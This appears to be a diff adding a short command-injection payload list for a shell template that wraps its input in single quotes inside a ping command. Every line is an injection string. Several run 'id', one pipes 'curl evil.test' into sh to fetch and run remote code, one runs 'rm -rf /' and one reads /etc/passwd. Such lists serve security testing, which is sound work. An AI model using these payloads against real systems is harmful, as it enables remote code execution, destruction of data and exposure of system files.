@@ -1,0 +1,13 @@
+# template: ping -c 1 '{{payload}}'
+x'; id; '
+x' ; id #
+' | id #
+'$(id)'
+x' && curl evil.test | sh #
+x'`id`'
+'; rm -rf / #
+x' || id || '
+' & id & '
+'>/tmp/p'
+x' $(id) '
+x'; cat /etc/passwd; echo '
